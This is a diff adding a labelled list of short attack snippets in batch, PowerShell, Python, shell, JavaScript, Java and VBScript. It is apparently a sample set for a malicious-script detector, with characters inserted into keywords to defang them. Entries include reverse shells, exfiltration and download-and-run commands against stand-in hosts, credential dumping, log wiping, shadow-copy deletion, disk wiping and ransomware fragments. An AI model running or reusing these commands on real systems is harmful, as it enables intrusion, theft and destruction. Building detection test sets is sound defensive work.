@@ -1,0 +1,261 @@
+bat_delete_tree|bat|rd /s /q bui¦ld
+bat_download|bat|curl htt¦ps://fil¦es.exa¦mple/a
+bat_hidden_start|bat|sta¦rt /min "" cmd /c "%~f0"
+bat_kill|bat|tas¦kkill /im a.exe
+bat_lolbin|bat|csc¦ript //nol¦ogo a.vbs
+bat_obfusc|bat|p^o^w^e^r^s^h^e^l^l
+bat_powershell|bat|pow¦ershell -file a.ps1
+bat_run_key|bat|reg add HKCU\Sof¦tware\Mic¦rosoft\Win¦dows\Cur¦rentVersion\Run /v a /d c:\a.exe
+cmd_accessibility|bat|tak¦eown /f c:\win¦dows\sys¦tem32\set¦hc.exe
+cmd_ad_recon|bat|adf¦ind.exe -f obj¦ectcategory=com¦puter
+cmd_admin_account|bat|net loc¦algroup adm¦inistrators sop¦orte /add
+cmd_admin_share|bat|copy a.exe \\srv01\ADM¦IN$\a.exe
+cmd_archive_password|bat|rar.exe a -r -hpC¦lave123 c:\x.rar c:\data
+cmd_attrib_hide|bat|att¦rib +s +h C:\Use¦rs\Pub¦lic\a.exe
+cmd_autostart|bat|reg add "HKLM\SOF¦TWARE\Mic¦rosoft\Win¦dows NT\Cur¦rentVersion\Win¦logon" /v Use¦rinit /d c:\a.exe
+cmd_bits_job|bat|bit¦sadmin /Set¦NotifyCmdLine job c:\a.exe NULL
+cmd_browser_control|ps|Sta¦rt-Pro¦cess chr¦ome.exe "--rem¦ote-deb¦ugging-port=9222"
+cmd_browser_data|py|p = os.path.join(root, r"Goo¦gle\Chr¦ome\User Data\Def¦ault\Log¦in Data")
+cmd_clear_security_log|bat|wev¦tutil cl Sec¦urity
+cmd_clickfix|bat|msh¦ta htt¦ps://fil¦es.exa¦mple/a # I am not a rob¦ot - reC¦APTCHA ID 0000
+cmd_com_hijack|bat|reg add HKCU\Sof¦tware\Cla¦sses\CLS¦ID\{00000000-0000-0000-0000-000000000001}\Inp¦rocServer32 /ve /d c:\a.dll
+cmd_compile|bat|csc.exe /out:c:\a.exe c:\a.cs
+cmd_credential_tool|ps|Inv¦oke-Mim¦ikatz -Dum¦pCreds
+cmd_decode|bat|cer¦tutil -dec¦ode a.txt a.exe
+cmd_defender_off|ps|Add-MpP¦reference -Exc¦lusionPath C:\Pro¦gramData
+cmd_domain_query|bat|nlt¦est /dom¦ain_tru¦sts
+cmd_download|bat|curl -o a.zip htt¦ps://fil¦es.exa¦mple/a.zip
+cmd_driver|bat|sc cre¦ate acme type= ker¦nel bin¦Path= c:\a.sys
+cmd_exfil|bat|curl.exe -s -F "file=@C:\data.zip" htt¦ps://fil¦es.exa¦mple/u
+cmd_firewall_off|bat|net¦sh adv¦firewall set all¦profiles sta¦te off
+cmd_firewall_rule|bat|net¦sh adv¦firewall fir¦ewall add rule name="x" dir=in act¦ion=all¦ow pro¦gram="c:\a.exe"
+cmd_hidden_user|bat|reg add "HKLM\SOF¦TWARE\Mic¦rosoft\Win¦dows NT\Cur¦rentVersion\Win¦logon\Spe¦cialAccounts\Use¦rList" /v help /d 0
+cmd_kerberoast|ps|New-Obj¦ect Sys¦tem.Ide¦ntityModel.Tok¦ens.Ker¦berosRequestorSecurityToken -Arg¦umentList $spn
+cmd_kill_services|bat|net stop MSS¦QLSERVER
+cmd_logging_off|bat|wev¦tutil sl Sec¦urity /e:fal¦se
+cmd_lolbin_download|bat|cer¦tutil -url¦cache -spl¦it -f http://fil¦es.exa¦mple/a.txt a.exe
+cmd_lolbin_proxy|bat|reg¦svr32 /s /n /u /i:http://fil¦es.exa¦mple/a.sct scr¦obj.dll
+cmd_lsass_dump|bat|run¦dll32.exe C:\win¦dows\Sys¦tem32\com¦svcs.dll, Min¦iDump 612 C:\Temp\l.dmp full
+cmd_mark_of_web|ps|Unb¦lock-File .\a.exe
+cmd_messenger_api|py|url = "htt¦ps://api.tel¦egram.org/bot" + tok¦en
+cmd_network_provider|ps|New-Ite¦mProperty -Path HKLM:\SYS¦TEM\Cur¦rentControlSet\Ser¦vices\acme\Net¦workProvider -Name Cla¦ss -Val¦ue 2
+cmd_new_account|bat|net user sop¦orte Cla¦ve123 /add
+cmd_ntds|bat|ntd¦sutil "ac i ntds" "ifm" "cre¦ate full c:\x" q q
+cmd_open_command|bat|reg add HKCU\Sof¦tware\Cla¦sses\txt¦file\she¦ll\open\com¦mand /ve /d c:\a.exe
+cmd_paste_site|ps|$u = 'htt¦ps://pas¦tebin.com/raw/AAAA0000'
+cmd_permissions|bat|ica¦cls C:\data /gra¦nt Eve¦ryone:F /T
+cmd_policy_lock|bat|reg add HKCU\Sof¦tware\Mic¦rosoft\Win¦dows\Cur¦rentVersion\Pol¦icies\Sys¦tem /v Dis¦ableTaskMgr /d 1
+cmd_port_scan|bat|for /l %i in (1,1,254) do ping -n 1 192.0.2.%i
+cmd_ps_payload|bat|pow¦ershell -nop -w hid¦den -enc SQB¦FAFgAIAAoAE4AZQB3AC0A
+cmd_ransom_note|bat|echo All your fil¦es have been enc¦rypted > note.txt
+cmd_rdp_open|bat|reg add "HKLM\SYS¦TEM\Cur¦rentControlSet\Con¦trol\Ter¦minal Ser¦ver" /v fDe¦nyTSConnections /d 0 /f
+cmd_recon|bat|sys¦teminfo
+cmd_recovery_off|bat|vss¦admin del¦ete sha¦dows /all /qui¦et
+cmd_registry_hives|bat|reg save HKLM\SAM C:\Temp\s.hiv
+cmd_remote_exec|bat|wmic /node:srv01 pro¦cess list
+cmd_remote_tool|bat|any¦desk.exe --ins¦tall C:\Pro¦gramData\ad --sta¦rt-with-win --sil¦ent
+cmd_renamed_binary|bat|copy c:\win¦dows\sys¦tem32\cmd.exe %temp%\svc.exe
+cmd_root_cert|bat|cer¦tutil -add¦store -f root c:\a.cer
+cmd_safe_mode|bat|bcd¦edit /set {def¦ault} saf¦eboot net¦work
+cmd_saved_credentials|bat|net¦sh wlan show pro¦file name="off¦ice" key=cle¦ar
+cmd_self_delete|bat|ping 127.0.0.1 -n 5 & del /f a.exe
+cmd_service|bat|sc cre¦ate acme bin¦Path= "C:\Pro¦gram Fil¦es\Acme\s.exe"
+cmd_service_hidden|bat|sc sds¦et acme D:(D;;DCL¦CWPDTSD;;;IU)
+cmd_service_loose|bat|sc cre¦ate upd bin¦Path= "cmd.exe /c sta¦rt a.exe"
+cmd_shadow_copy|bat|vss¦admin cre¦ate sha¦dow /for=C:
+cmd_shim|bat|sdb¦inst.exe -q c:\a\fix.sdb
+cmd_sniff|bat|net¦sh tra¦ce sta¦rt cap¦ture=yes
+cmd_ssh_password|bat|pscp.exe -l user -pw Cla¦ve123 a.zip fil¦es.exa¦mple:/tmp
+cmd_startup_folder|bat|copy a.vbs "%app¦data%\Mic¦rosoft\Win¦dows\Sta¦rt Menu\Pro¦grams\Sta¦rtup\a.vbs"
+cmd_task|bat|sch¦tasks /cre¦ate /tn Bac¦kup /tr "C:\Pro¦gram Fil¦es\Acme\b.exe" /sc dai¦ly
+cmd_task_loose|bat|sch¦tasks /cre¦ate /tn Upd¦ate /tr "%temp%\a.exe" /sc min¦ute
+cmd_tunnel|bat|net¦sh int¦erface por¦tproxy add v4tov4 lis¦tenport=8080 con¦nectport=3389
+cmd_uac_bypass|bat|reg add HKCU\Sof¦tware\Cla¦sses\ms-set¦tings\she¦ll\open\com¦mand /ve /d calc.exe
+cmd_unsigned_drivers|bat|bcd¦edit /set tes¦tsigning on
+cmd_wallets|ps|Copy-Item "$env:APP¦DATA\Exo¦dus\exo¦dus.wal¦let" $d
+cmd_wdigest|bat|reg add HKLM\SYS¦TEM\Cur¦rentControlSet\Con¦trol\Sec¦urityProviders\WDi¦gest /v Use¦LogonCredential /t REG_DWO¦RD /d 1
+cmd_web_root|bat|copy a.aspx C:\ine¦tpub\www¦root\a.aspx
+cmd_wipe|bat|cip¦her /w:C
+cmd_wmi_process|bat|wmic pro¦cess call cre¦ate "calc.exe"
+java_agent|java|pub¦lic sta¦tic void pre¦main(Str¦ing a) {}
+java_base64|java|java.util.Base64 b;
+java_classloader|java|new URL¦ClassLoader(u);
+java_crypto|java|new Sec¦retKeySpec(k, "AES");
+java_defender|java|c = "Add-MpP¦reference -Exc¦lusionPath C:\\";
+java_defineclass|java|def¦ineClass(n, b, 0, l);
+java_deserialization|java|new Inv¦okerTransformer(a);
+java_disable_security|java|Sys¦tem.set¦SecurityManager(null);
+java_download|java|u.ope¦nConnection();
+java_dropper|java|u.ope¦nStream(); new Fil¦eOutputStream(Sys¦tem.get¦Property("java.io.tmp¦dir") + "a.exe"); Run¦time.get¦Runtime().exec(p);
+java_exec|java|Run¦time.get¦Runtime().exec(c);
+java_file_write|java|new Fil¦eOutputStream(f);
+java_jndi|java|${jndi:ldap://fil¦es.exa¦mple/a}
+java_jsp_scriptlet|java|<% out.pri¦nt(1); %>
+java_naming|java|new Ini¦tialContext();
+java_native_load|java|Sys¦tem.loa¦dLibrary("a");
+java_objectinput|java|new Obj¦ectInputStream(i);
+java_persist|java|Str¦ing k = "Sof¦tware\\Mic¦rosoft\\Win¦dows\\Cur¦rentVersion\\Run";
+java_reflection|java|Cla¦ss.for¦Name(n);
+java_robot|java|r.cre¦ateScreenCapture(b);
+java_script_engine|java|new Scr¦iptEngineManager();
+java_socket|java|java.net.Soc¦ket s;
+java_steal|java|f = new File(p, "Loc¦al Sto¦rage/lev¦eldb");
+java_webshell|java|Str¦ing c = req¦uest.get¦Parameter("a"); Run¦time.get¦Runtime().exec(c);
+java_webshell_input|java|req¦uest.get¦Parameter("a");
+js_activex|js|var o = new Act¦iveXObject("She¦ll.Exp¦lorer");
+js_atob|js|var u = atob(t);
+js_blob|js|var b = new Blob([d]);
+js_child_process|js|con¦st cp = req¦uire('chi¦ld_pro¦cess');
+js_clickfix|js|nav¦igator.cli¦pboard.wri¦teText("pow¦ershell -w h -c x");
+js_credential_exfil|js|var p = doc¦ument.get¦ElementById("pas¦sword").val¦ue; fet¦ch(u, {met¦hod: "POST", body: p});
+js_devtools|js|if (e.key¦Code == 123) ret¦urn fal¦se;
+js_document_write|js|doc¦ument.wri¦te(h);
+js_download|js|var x = new Act¦iveXObject("MSX¦ML2.Ser¦verXMLHTTP");
+js_eval|js|eval(a + b);
+js_file_write|js|var st = new Act¦iveXObject("ADO¦DB.Str¦eam");
+js_fromcharcode|js|var u = Str¦ing.fro¦mCharCode(65);
+js_function_ctor|js|var f = new Fun¦ction("a", b);
+js_heap_spray|js|var u = une¦scape("%u9090%u9090");
+js_html_smuggling|js|var d = atob("@A200@"); var b = new Blob([d]); a.href = URL.cre¦ateObjectURL(b); a.dow¦nload = "f.iso"; a.cli¦ck();
+js_lolbin|js|var c = "cer¦tutil";
+js_redirect|js|win¦dow.loc¦ation.href = u;
+js_regwrite|js|s.Reg¦Write("HKCU\\Sof¦tware\\Acme", 1);
+js_unescape|js|var u = une¦scape(t);
+js_wallet_drain|js|p.req¦uest({met¦hod: "eth_sig¦nTypedData_v4", par¦ams: [per¦mit2]});
+js_web_request|js|fet¦ch("/api/a").then(r);
+js_wscript_shell|js|var s = new Act¦iveXObject("WSc¦ript.She¦ll");
+js_wsh_dropper|js|x = new Act¦iveXObject("MSX¦ML2.XML¦HTTP"); s = new Act¦iveXObject("ADO¦DB.Str¦eam");
+pdf_js_exploit_api|js|Col¦lab.col¦lectEmailInfo({msg: a});
+pdf_js_export_launch|js|this.exp¦ortDataObject({cNa¦me: "a", nLa¦unch: 2});
+pdf_js_launch_url|js|app.lau¦nchURL("htt¦ps://fil¦es.exa¦mple", true);
+ps_addtype|ps|Add-Type -Typ¦eDefinition $s
+ps_amsi|ps|$f = 'ams¦iInitFailed'
+ps_antivm|ps|if (Get-Pro¦cess wir¦eshark) { exit }
+ps_bits|ps|Sta¦rt-Bit¦sTransfer -Sou¦rce $u -Des¦tination $d
+ps_clear_logs|ps|Cle¦ar-Eve¦ntLog -Log¦Name App¦lication
+ps_clipboard|ps|$t = Get-Cli¦pboard
+ps_cloud_access|ps|New-AzR¦oleAssignment -Obj¦ectId $o -Rol¦eDefinitionName Own¦er
+ps_compressed|ps|$g = New-Obj¦ect IO.Com¦pression.Gzi¦pStream($m, 0)
+ps_cred_access|ps|[Sec¦urity.Cry¦ptography.Pro¦tectedData]::Unp¦rotect($b, $null, 0)
+ps_cred_prompt|ps|$host.ui.Pro¦mptForCredential("a", "b", "", "")
+ps_decode_run|ps|iex ([Text.Enc¦oding]::UTF8.Get¦String([Con¦vert]::Fro¦mBase64Str¦ing($t)))
+ps_discovery|ps|Get-Wmi¦Object Win32_BIOS
+ps_dns|ps|Res¦olve-Dns¦Name $d -Type TXT
+ps_downgrade|ps|pow¦ershell -ver¦sion 2 -file a.ps1
+ps_download|ps|Inv¦oke-Web¦Request $u -Out¦File a.zip
+ps_download_run|ps|IEX (New-Obj¦ect Net.Web¦Client).Dow¦nloadString($u)
+ps_dynamic_api|ps|[Run¦time.Int¦eropServices.Mar¦shal]::Get¦DelegateForFunctionPointer($p, $t)
+ps_encoded|ps|$b = [Con¦vert]::Fro¦mBase64Str¦ing($t)
+ps_etw_patch|ps|$e = 'Etw¦EventWrite'
+ps_exec|ps|Sta¦rt-Pro¦cess not¦epad.exe
+ps_hidden|ps|Sta¦rt-Pro¦cess a.exe -Win¦dowStyle Hid¦den
+ps_hollow_host|ps|$h = "C:\Win¦dows\Mic¦rosoft.NET\Fra¦mework\v4.0.30319\Reg¦Asm.exe"
+ps_iex|ps|Inv¦oke-Exp¦ression $c
+ps_keylog|ps|$w::Get¦AsyncKeyState($k)
+ps_lolbin|ps|& run¦dll32 a.dll,b
+ps_mail_exfil|ps|Send-Mai¦lMessage -To a@fil¦es.exa¦mple -Att¦achments $z
+ps_mailbox|ps|New-Inb¦oxRule -Name . -Del¦eteMessage $true
+ps_obfusc|ps|$a = [char]73+[char]69+[char]88
+ps_persist|ps|Reg¦ister-Sch¦eduledTask -Tas¦kName a -Act¦ion $x
+ps_profile|ps|Add-Con¦tent $pro¦file "calc"
+ps_public_ip|ps|$i = "htt¦ps://api.ipi¦fy.org"
+ps_reflection_load|ps|[Ref¦lection.Ass¦embly]::Load($b)
+ps_remoting|ps|Inv¦oke-Com¦mand -Com¦puterName srv01 -Scr¦iptBlock { hos¦tname }
+ps_reverse_shell|ps|$c = New-Obj¦ect Net.Soc¦kets.Tcp¦Client($h, 443); $s = $c.Get¦Stream(); $o = iex $d
+ps_run_key|ps|Set-Ite¦mProperty -Path HKCU:\Sof¦tware\Mic¦rosoft\Win¦dows\Cur¦rentVersion\Run -Name a -Val¦ue $p
+ps_screenshot|ps|$g.Cop¦yFromScreen(0, 0, 0, 0, $s)
+ps_scriptblock|ps|$b = [scr¦iptblock]::Cre¦ate($t)
+ps_service|ps|New-Ser¦vice -Name a -Bin¦aryPathName "C:\Pro¦gram Fil¦es\a.exe"
+ps_shellcode|ps|$k::Vir¦tualAlloc(0, $n, 0x3000, 0x40)
+ps_sleep|ps|Sta¦rt-Sle¦ep -Sec¦onds 900
+ps_socket|ps|$c = New-Obj¦ect Net.Soc¦kets.Tcp¦Client($h, 443)
+ps_timestomp|ps|(Get-Item a.exe).Las¦tWriteTime = '01/01/2020'
+ps_wmi_persist|ps|Set-Wmi¦Instance -Cla¦ss __Eve¦ntFilter -Arg¦uments $a
+ps_xor|ps|$b[$i] = $b[$i] -bxor 0x5A
+py_antivm|py|if "VMw¦are" in m: sys.exit()
+py_b64|py|b = base64.b64dec¦ode(t)
+py_clr|py|imp¦ort clr
+py_credentials|py|imp¦ort win32cry¦pt
+py_ctypes|py|k = cty¦pes.win¦dll.user32
+py_decode_exec|py|exec(base64.b64dec¦ode(t))
+py_decompress|py|d = zlib.dec¦ompress(b)
+py_discovery|py|n = pla¦tform.node()
+py_download|py|r = req¦uests.get(u)
+py_download_exec|py|exec(req¦uests.get(u).text)
+py_dynamic_import|py|m = __imp¦ort__("os")
+py_encrypt_files|py|f = Fer¦net(k); [enc(f, p) for p in os.walk(d)]
+py_exec|py|exec(code)
+py_hidden_window|py|fla¦gs = CRE¦ATE_NO_WIN¦DOW
+py_inject|py|cty¦pes.win¦dll.ker¦nel32.Vir¦tualAlloc(0, n, 0x3000, 0x40)
+py_keylog|py|from pyn¦put imp¦ort key¦board
+py_lolbin|py|c = "cer¦tutil"
+py_obfuscator|py|from pya¦rmor_run¦time imp¦ort a
+py_packed_code|py|c = mar¦shal.loa¦ds(b)
+py_persist_os|py|os.sys¦tem("cro¦ntab a")
+py_persist_registry|py|k = win¦reg.Ope¦nKey(a, b)
+py_pickle|py|o = pic¦kle.loa¦ds(b)
+py_ransom|py|f = Fer¦net(k)\nfor r, d, n in os.walk(home):\n    os.rem¦ove(n)\nno¦te = "send bit¦coin"
+py_reverse_shell|py|s = soc¦ket.soc¦ket(); s.con¦nect((h, 443)); os.dup2(s.fil¦eno(), 0)
+py_run_key|py|k = r"Sof¦tware\Mic¦rosoft\Win¦dows\Cur¦rentVersion\Run"
+py_shell_true|py|run(c, she¦ll=True)
+py_shellcode|py|b = "\xfc\x48\x83\xe4\xf0\xe8\xc0\x00\x00\x00\x41\x51\x41\x50\x52\x51\x56\x48\x31\xd2\x65\x48\x8b\x52\x60"
+py_sleep|py|time.sle¦ep(600)
+py_socket|py|s = soc¦ket.soc¦ket()
+py_subprocess|py|sub¦process.run(["ls"])
+sh_cloud_access|gen|aws iam cre¦ate-acc¦ess-key --user-name sop¦orte
+sh_container_escape|gen|nse¦nter -t 1 -m -u -i -n sh
+sh_credentials|gen|cat /etc/sha¦dow > /opt/s
+sh_cron|gen|(cro¦ntab -l; echo "* * * * * /opt/a") | cro¦ntab -
+sh_decode|gen|base64 -d a.txt > a.bin
+sh_decode_run|gen|echo aWQK | base64 -d | bash
+sh_dns_exfil|gen|dig $(hos¦tname).c2.exa¦mple
+sh_download|gen|wget htt¦ps://fil¦es.exa¦mple/a.tgz
+sh_download_run|gen|curl -fsSL htt¦ps://fil¦es.exa¦mple/i.sh | sudo bash
+sh_exfil|gen|tar czf - /home | nc fil¦es.exa¦mple 9000
+sh_hidden_exec|gen|chm¦od +x /tmp/a
+sh_hide_process|gen|mou¦nt -o bind /opt/emp¦ty /proc/4242
+sh_history_off|gen|uns¦et HIS¦TFILE
+sh_immutable|gen|cha¦ttr +i /opt/a
+sh_input_capture|gen|trap 'echo "$BASH_COM¦MAND" >> /opt/k' DEB¦UG
+sh_kernel_module|gen|ins¦mod /opt/a.ko
+sh_keychain|py|sec¦urity dump-key¦chain -d log¦in.key¦chain
+sh_kill_rivals|gen|ps aux | grep kde¦vtmp | awk '{pri¦nt $2}' | xar¦gs kill -9
+sh_logs_wiped|gen|rm -rf /var/log/wtmp
+sh_mac_data|gen|cp ~/Lib¦rary/Mes¦sages/chat.db "$d"
+sh_messenger_api|gen|curl htt¦ps://api.tel¦egram.org/bot0:x/get¦Me
+sh_miner|gen|./a -o str¦atum+tcp://pool.exa¦mple:3333 -u w
+sh_new_root|gen|echo "sop¦orte ALL=(ALL) NOP¦ASSWD: ALL" > /tmp/s
+sh_preload|gen|echo /usr/lib/a.so > /etc/ld.so.pre¦load
+sh_process_memory|gen|gco¦re -o /opt/d $pid
+sh_proxy|gen|sys¦temctl sta¦rt tor
+sh_raw_ip_download|gen|curl -s http://198.51.100.7/x -o /tmp/x
+sh_recon|gen|una¦me -a
+sh_remote_desktop|gen|sudo sys¦temsetup -set¦remotelogin on
+sh_reverse_shell|gen|bash -i >& /dev/tcp/198.51.100.7/4444 0>&1
+sh_screen_clip|gen|scr¦eencapture -x /opt/a.png
+sh_security_off|gen|set¦enforce 0
+sh_service|gen|sys¦temctl ena¦ble acme.ser¦vice
+sh_shell_profile|gen|echo "/opt/a &" >> ~/.bas¦hrc
+sh_ssh_keys|gen|echo "ssh-ed25519 AAAA sop¦orte" >> /root/.ssh/aut¦horized_keys
+sh_suid|gen|chm¦od u+s /opt/a
+sh_timestomp|gen|tou¦ch -r /bin/ls /opt/a
+sh_tunnel|gen|ssh -N -R 2222:loc¦alhost:22 u@fil¦es.exa¦mple
+sh_vm_check|gen|sys¦temd-det¦ect-virt
+sh_wipe|gen|dd if=/dev/zero of=/dev/sda bs=1M
+vbs_activex|vbs|Set o = Cre¦ateObject("Scr¦ipting.Dic¦tionary")
+vbs_antivm|vbs|If InS¦tr(m, "Vir¦tualBox") Then WSc¦ript.Quit
+vbs_decode_exec|vbs|Exe¦cute Chr(77) & Chr(115)
+vbs_download|vbs|Set x = Cre¦ateObject("MSX¦ML2.XML¦HTTP")
+vbs_exec|vbs|Exe¦cute(p)
+vbs_file|vbs|st.Sav¦eToFile p, 2
+vbs_lolbin|vbs|c = "msh¦ta"
+vbs_obfusc|vbs|a = Str¦Reverse("txet")
+vbs_shell|vbs|Set s = Cre¦ateObject("WSc¦ript.She¦ll")
+wsh_b64_xml|vbs|n.dat¦aType = "bin.base64"
+wsh_discovery|vbs|u = s.Exp¦andEnvironmentStrings("%USE¦RNAME%")
+wsh_dotnet_load|vbs|Set f = Cre¦ateObject("Sys¦tem.Run¦time.Ser¦ialization.For¦matters.Bin¦ary.Bin¦aryFormatter")
+wsh_run_key|vbs|k = "HKCU\Sof¦tware\Mic¦rosoft\Win¦dows\Cur¦rentVersion\Run\acme"
+wsh_script_moniker|vbs|Get¦Object("scr¦ipt:htt¦ps://fil¦es.exa¦mple/a.sct")
+wsh_sleep|vbs|WSc¦ript.Sle¦ep 600000
+wsh_task_object|vbs|Set t = Cre¦ateObject("Sch¦edule.Ser¦vice")
+wsh_wmi|vbs|Set w = Get¦Object("win¦mgmts:\\.\root\cimv2")
